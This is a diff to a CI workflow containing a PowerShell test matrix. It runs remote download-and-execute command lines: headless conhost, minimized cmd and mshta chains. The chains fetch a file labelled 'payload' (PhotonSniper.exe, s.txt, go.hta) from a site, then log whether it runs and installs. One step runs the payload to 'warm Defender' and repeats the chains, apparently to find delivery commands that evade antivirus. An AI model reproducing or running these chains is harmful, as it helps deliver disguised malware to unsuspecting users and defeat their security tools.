@@ -84,6 +84,7 @@ jobs:
           $base = Snap
           function TestCmd($name, $cmdline) {
             Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+            Get-Process -ErrorAction SilentlyContinue | Where-Object { $_.Name -like "pht_*" } | Stop-Process -Force -ErrorAction SilentlyContinue
             Start-Sleep -Milliseconds 500
             L ("=== TEST " + $name + " @ " + (Get-Date).ToString("HH:mm:ss") + " ===")
             L ("CMD: " + $cmdline)
@@ -91,21 +92,39 @@ jobs:
             L ("RESULT: " + $r)
             Start-Sleep -Seconds 8
             ShowNew $name
-            $procs = @(Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue)
-            L ("PhotonSniper procs: " + $procs.Count)
+            $procs = @(Get-Process -ErrorAction SilentlyContinue | Where-Object { $_.Name -eq "PhotonSniper" -or $_.Name -like "pht_*" })
+            L ("payload procs: " + (($procs | ForEach-Object { $_.Name + ":" + $_.Id }) -join ","))
             $inst = "$env:LOCALAPPDATA\Programs\Photon Sniper\PhotonSniper.exe"
             L ("installed: " + (Test-Path $inst))
             if (Test-Path $inst) { L ("  installed size=" + (Get-Item $inst).Length) }
+            $procs | ForEach-Object { Stop-Process -Id $_.Id -Force -ErrorAction SilentlyContinue }
             Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
             Start-Sleep -Seconds 1
           }
-          TestCmd "A_conhost_cmd_chain_s_txt" ('conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_a.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_a.cmd""')
-          TestCmd "F_conhost_cmd_exe_start" ('conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_f.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && start "" "%TEMP%\pht_f.exe""')
-          TestCmd "E_cmd_exe_start" ('cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_e.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && start "" "%TEMP%\pht_e.exe""')
-          TestCmd "H_cmd_full_install_chain" ('cmd /c "if not exist "%LOCALAPPDATA%\Programs\Photon Sniper" mkdir "%LOCALAPPDATA%\Programs\Photon Sniper" & curl -fsSL --retry 2 -o "%LOCALAPPDATA%\Programs\Photon Sniper\PhotonSniper.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && start "" "%LOCALAPPDATA%\Programs\Photon Sniper\PhotonSniper.exe""')
-          TestCmd "I_mshta_go_hta" ('mshta ' + $site + '/go.hta?v=220')
-          TestCmd "J_mshta_go_hta_quoted" ('mshta "' + $site + '/go.hta?v=220"')
-          TestCmd "K_cmd_chain_call_exe" ('cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_k.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && "%TEMP%\pht_k.exe""')
+          TestCmd "A_conhost_chain_pre" ('conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_a.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_a.cmd""')
+          TestCmd "B_cmd_chain_pre" ('cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_b.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_b.cmd""')
+          L "=== run payload once (to warm Defender) ==="
+          $env:PHOTON_NO_STARTUP = '1'
+          $env:QUIZ_LOG = "$env:TEMP\photon_warm.log"
+          $psi = New-Object System.Diagnostics.ProcessStartInfo
+          $psi.FileName = "C:\DefenderScanTmp\run_plain\PhotonSniper.exe"
+          New-Item -ItemType Directory -Force -Path "C:\DefenderScanTmp\run_plain" | Out-Null
+          Copy-Item "assets\PhotonSniper.com" $psi.FileName -Force
+          if (Test-Path $psi.FileName) {
+          $psi.UseShellExecute = $false
+          $wp = [System.Diagnostics.Process]::Start($psi)
+          Start-Sleep -Seconds 30
+          L ("warm payload pid=" + $wp.Id + " alive=" + (-not $wp.HasExited))
+          Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | ForEach-Object { Stop-Process -Id $_.Id -Force -ErrorAction SilentlyContinue }
+          } else { L "warm payload missing" }
+          ShowNew "warm"
+          Start-Sleep -Seconds 3
+          TestCmd "A_conhost_chain_post1" ('conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_a.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_a.cmd""')
+          TestCmd "A_conhost_chain_post2" ('conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_a.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_a.cmd""')
+          TestCmd "L_conhost_cmd_start_nq" ('conhost --headless cmd /c curl -fsSL --retry 2 -o %TEMP%\pht_l.exe ' + $site + '/assets/PhotonSniper.com?v=220 && start %TEMP%\pht_l.exe')
+          TestCmd "N_cmd_startmin_chain" ('cmd /c start "" /min cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_n.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_n.cmd""')
+          TestCmd "O_cmd_startmin_exe" ('cmd /c start "" /min cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_o.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && start "" "%TEMP%\pht_o.exe""')
+          TestCmd "B_cmd_chain_post" ('cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_b.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_b.cmd""')
           L "=== end matrix ==="
           $log | Out-File -FilePath cmdline-result.txt -Encoding utf8
           git config user.name "scan-bot"
